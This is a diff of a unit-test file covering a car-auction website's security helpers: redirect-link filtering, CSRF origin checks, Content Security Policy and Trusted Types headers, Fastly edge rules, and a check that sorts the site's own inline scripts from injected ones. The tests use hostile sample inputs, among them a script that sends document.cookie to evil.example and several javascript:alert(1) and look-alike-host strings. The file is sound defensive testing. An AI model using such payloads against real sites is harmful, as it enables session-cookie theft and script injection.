@@ -1,15 +1,22 @@
 // Security helpers: safe "next" links, refusing requests from other sites, and what goes into the admin log.
 // node --experimental-strip-types tests/unit/security.test.mjs
-import { safePath } from '../../src/lib/safePath.ts';
+import { ourPage, safePath } from '../../src/lib/safePath.ts';
 import { crossSite } from '../../src/lib/csrf.ts';
 import { auditDetail } from '../../src/lib/redact.ts';
 import { needsSignIn } from '../../src/lib/signinPaths.ts';
-import { SECURITY_HEADERS, contentSecurityPolicy, inlineScripts, originOf } from '../../src/lib/webSecurity.ts';
+import { SECURITY_HEADERS, contentSecurityPolicy, inlineScripts, originOf, ourScripts } from '../../src/lib/webSecurity.ts';
+import { SITE_FILE } from '../../src/lib/siteFiles.ts';
 import { APP_LINK_PATHS, appleAppSiteAssociation, assetLinks, securityTxt } from '../../src/lib/appLinks.ts';
-import { readFileSync } from 'node:fs';
+import { readFileSync, readdirSync } from 'node:fs';
 
 let pass = 0, fail = 0;
 const ok = (name, cond, extra = '') => { if (cond) pass++; else { fail++; console.log('FAIL', name, extra); } };
+
+// ---------- ourPage: what a browser kept (the searches it remembers) is only ever a page of ours ----------
+ok('ourPage: a page of ours, as it was', ourPage('/auctions?q=hilux#top') === '/auctions?q=hilux#top' && ourPage('/') === '/' && ourPage('/stores/westside-trucks') === '/stores/westside-trucks');
+ok('ourPage: written as an address is, once', ourPage('/auctions?q=big truck "x"') === '/auctions?q=big%20truck%20%22x%22' && ourPage('/auctions?q=100%25%20off&make=Citro%C3%ABn') === '/auctions?q=100%25%20off&make=Citro%C3%ABn'
+  && ourPage(ourPage('/auctions?q=a b%')) === ourPage('/auctions?q=a b%'));
+ok('ourPage: never anything else', ['https://evil.example/x', '//evil.example/x', '/\\evil.example', '\\\\evil.example', '/\u0009/evil.example', 'javascript:alert(1)', ' /auctions', 'auctions', '', '/\ud800', null, undefined, 7, {}].every((x) => ourPage(x) === null));
 
 // ---------- safePath: a "next" link can only go somewhere on this site ----------
 ok('safePath: a normal page', safePath('/lot/10432') === '/lot/10432');
@@ -35,6 +42,8 @@ ok('csrf: GET is never blocked', !crossSite({ ...base, method: 'GET', headers: H
 ok('csrf: same origin POST allowed', !crossSite({ ...base, method: 'POST', headers: H({ origin: 'https://tyrebiter.com.au', host: 'tyrebiter.com.au' }) }));
 ok('csrf: other origin POST blocked', crossSite({ ...base, method: 'POST', headers: H({ origin: 'https://evil.example', host: 'tyrebiter.com.au' }) }));
 ok('csrf: look-alike origin blocked', crossSite({ ...base, method: 'POST', headers: H({ origin: 'https://tyrebiter.com.au.evil.example', host: 'tyrebiter.com.au' }) }));
+ok('csrf: our own name without https blocked', crossSite({ ...base, method: 'POST', headers: H({ origin: 'http://tyrebiter.com.au', host: 'tyrebiter.com.au', 'x-forwarded-proto': 'https' }) })
+  && !crossSite({ ...base, method: 'POST', headers: H({ origin: 'http://localhost:3000', host: 'localhost:3000' }) }));
 ok('csrf: origin "null" blocked', crossSite({ ...base, method: 'POST', headers: H({ origin: 'null', host: 'tyrebiter.com.au' }) }));
 ok('csrf: behind a proxy uses the forwarded host', !crossSite({ ...base, method: 'DELETE', headers: H({ origin: 'https://tyrebiter.com.au', host: 'internal:3000', 'x-forwarded-host': 'tyrebiter.com.au' }) }));
 ok('csrf: no origin but cross-site fetch blocked', crossSite({ ...base, method: 'POST', headers: H({ 'sec-fetch-site': 'cross-site' }) }));
@@ -72,7 +81,20 @@ ok('inline scripts: none in a plain page', inlineScripts('<p>no scripts</p>').le
 const csp = contentSecurityPolicy(['abc=', 'abc=', 'def='], { https: true, media: ['https://photos.example/storage', 'not a url'] });
 ok('policy: each fingerprint once', csp.includes("script-src 'self' 'sha256-abc=' 'sha256-def='"), csp);
 ok('policy: never inline scripts or eval', !/script-src[^;]*'unsafe-(inline|eval)'/.test(csp), csp);
-ok('policy: framing, plugins and other sites refused', ["frame-ancestors 'none'", "object-src 'none'", "base-uri 'self'", "form-action 'self'", "default-src 'self'", "connect-src 'self'"].every((d) => csp.includes(d)), csp);
+ok('policy: framing, plugins, workers and other sites refused, and whatever a browser learns to load tomorrow', ["default-src 'none'", "frame-ancestors 'none'", "object-src 'none'", "worker-src 'none'", "base-uri 'self'", "form-action 'self'", "connect-src 'self'"]
+  .every((d) => csp.split('; ').includes(d)), csp);
+ok("policy: words never turned into markup but by Angular's own cleaning, and what's refused is told to us", ["require-trusted-types-for 'script'", 'trusted-types angular angular#bundler angular#unsafe-bypass', 'report-uri /api/blocked', 'report-to blocked']
+  .every((d) => csp.split('; ').includes(d)) && SECURITY_HEADERS['Reporting-Endpoints'] === 'blocked="/api/blocked"', csp);
+// a script that got onto a page any way but ours isn't given a fingerprint, so no browser runs it
+const built = new Set(['if(/tb_in=/.test(document.cookie))x()', '(()=>{})()']);
+const replay = 'window.__jsaction_bootstrap(document.body,"ng",["click","change"],["focus"]);';
+const sorted = ourScripts(`${page}<script>${replay}</script><script>${replay}alert(1)</script><script>fetch("https://evil.example?"+document.cookie)</script>`, built);
+ok("whose script it is: only the lines we built, and Angular's own with nothing but events' names in it", JSON.stringify(sorted.ours) === JSON.stringify(['if(/tb_in=/.test(document.cookie))x()', '(()=>{})()', replay])
+  && JSON.stringify(sorted.others) === JSON.stringify(['m()', `${replay}alert(1)`, 'fetch("https://evil.example?"+document.cookie)']), JSON.stringify(sorted));
+ok('whose script it is: nothing dressed up as it', ['window.__jsaction_bootstrap(document.body,"ng",["click"],[alert(1)]);', 'window.__jsaction_bootstrap(document.body,"ng",[],[]);x()', ' x;window.__jsaction_bootstrap(document.body,"ng",[],[]);', 'window.__jsaction_bootstrap(document.body,"ng",["click"+x()],[]);']
+  .every((s) => ourScripts(`<script>${s}</script>`, built).ours.length === 0));
+ok('headers: nobody else opens our windows or puts anything of ours in a page of theirs', SECURITY_HEADERS['Cross-Origin-Opener-Policy'] === 'same-origin' && SECURITY_HEADERS['Cross-Origin-Resource-Policy'] === 'same-origin'
+  && /payment=\(\)/.test(SECURITY_HEADERS['Permissions-Policy']) && /publickey-credentials-get=\(self\)/.test(SECURITY_HEADERS['Permissions-Policy']));
 ok('policy: photos from their own address when it differs', /img-src 'self' data: blob: https:\/\/photos\.example;/.test(csp) && !csp.includes('not a url'), csp);
 ok('policy: HTTPS upgrade only on the live site', csp.endsWith('upgrade-insecure-requests') && !contentSecurityPolicy([], { https: false }).includes('upgrade-insecure'));
 ok('origin: only web addresses', originOf('https://a.example:8443/x?y') === 'https://a.example:8443' && originOf('javascript:alert(1)') === '' && originOf('') === '');
@@ -96,6 +118,30 @@ const txt = securityTxt('security@tyrebiter.example', 'https://tyrebiter.example
 ok('security.txt: contact, canonical and policy', txt.includes('Contact: mailto:security@tyrebiter.example') && txt.includes('Canonical: https://tyrebiter.example/.well-known/security.txt')
   && txt.includes('Policy: https://tyrebiter.example/security-policy'), txt);
 ok('security.txt: runs out 180 days ahead, at midnight', txt.includes('Expires: 2027-06-17T00:00:00.000Z'), txt);
+
+// ---------- the edge (infra/fastly.tf): what it refuses before it ever reaches us ----------
+const fastly = readFileSync(new URL('../../infra/fastly.tf', import.meta.url), 'utf8');
+const edgeFile = /^\s*site_file\s*=\s*"(.+)"\s*$/m.exec(fastly)?.[1].replaceAll('\\\\', '\\');
+const names = ['/main-ABCD1234.js', '/chunk-ZZ9_a-b1.js', '/styles-QWERTY12.css', '/media/inter-ABCDEFGH.woff2', '/x.js', '/uploads/main-ABCD1234.js', '/main.js', '/lot-photos/a.js', '/main-ABCD1234.js.html', '/%2e%2e/main-ABCD1234.js'];
+ok("the edge knows our own files as the website does, and gives nothing else as a script", !!edgeFile && names.every((n) => new RegExp(edgeFile).test(n) === SITE_FILE.test(n)), `${edgeFile} ${SITE_FILE}`);
+const strict = /strict_recv\s*=\s*<<-VCL([\s\S]*?)\n\s*VCL/.exec(fastly)?.[1] ?? '';
+ok("the edge takes off whatever only we say: nobody can claim to have come through it, or to be somewhere they aren't", ['X-Edge-Secret', 'X-Received', 'X-Geo-Country', 'X-Geo-Region', 'X-For', 'X-Forwarded-For', 'X-Original-URL', 'X-Rewrite-URL', 'Forwarded']
+  .every((h) => strict.includes(`unset req.http.${h};`)), strict.slice(0, 400));
+ok("the edge: the whole site can be shut there by hand, with no kept copy given, and only other computers' words let by", /table\.lookup\(doors, "shut", "no"\) == "yes"/.test(strict) && /stale\.exists && obj\.status != 604/.test(fastly)
+  && /name = "doors"/.test(fastly) && /items\s+= \{ shut = "no" \}\s+manage_items\s+= false/.test(fastly) && !/auth|admin/.test(/== "yes" && req\.url\.path !~ "([^"]+)"/.exec(strict)[1]));
+ok('the edge: only what a browser or an app of ours ever asks with', /error 602/.test(strict) && ['GET', 'HEAD', 'POST', 'PUT', 'PATCH', 'DELETE', 'OPTIONS'].every((m) => strict.includes(m)) && !/"TRACE"|"CONNECT"/.test(strict.replace(/#.*/g, '')));
+
+// ---------- a live site that's missing something it can't be safe without never starts (Security/Safe.cs) ----------
+const safe = readFileSync(new URL('../../api/src/Tyrebiter.Api/Security/Safe.cs', import.meta.url), 'utf8');
+const program = readFileSync(new URL('../../api/src/Tyrebiter.Api/Program.cs', import.meta.url), 'utf8');
+ok('the live site: refuses to start in test mode, or without its secrets', ['TestMode', 'Edge:Secret', 'Links:Secret', 'Vault:Key'].every((k) => safe.includes(k)) && (program.match(/Safe\.Check\(/g) ?? []).length === 2);
+
+// our robot takes anything in a page that starts as an event's own script does ("onclick=") for somebody else's doing, and wakes whoever's on call (Early/OurPages.cs):
+// so nothing we write starts that way, whatever it's for ("only=" did, and would have woken them every half hour)
+const site = new URL('../../web/src/', import.meta.url);
+const pages = [...readdirSync(new URL('app/', site), { recursive: true }).map((f) => `app/${f}`).filter((f) => /\.(ts|html)$/.test(f) && !f.endsWith('.spec.ts')), 'index.html'];
+const starts = pages.flatMap((f) => [...readFileSync(new URL(f, site), 'utf8').matchAll(/[\s`'"]\[?(?:attr\.)?(on[a-z-]*)=["'`]|\[attr\.(on[a-z-]*)\]/g)].map((m) => `${f}: ${m[1] ?? m[2]}`));
+ok('the website: nothing we write on a tag starts as an event does', pages.length > 200 && !starts.length, starts);
 
 console.log(`${pass} passed, ${fail} failed`);
 if (fail) process.exit(1);
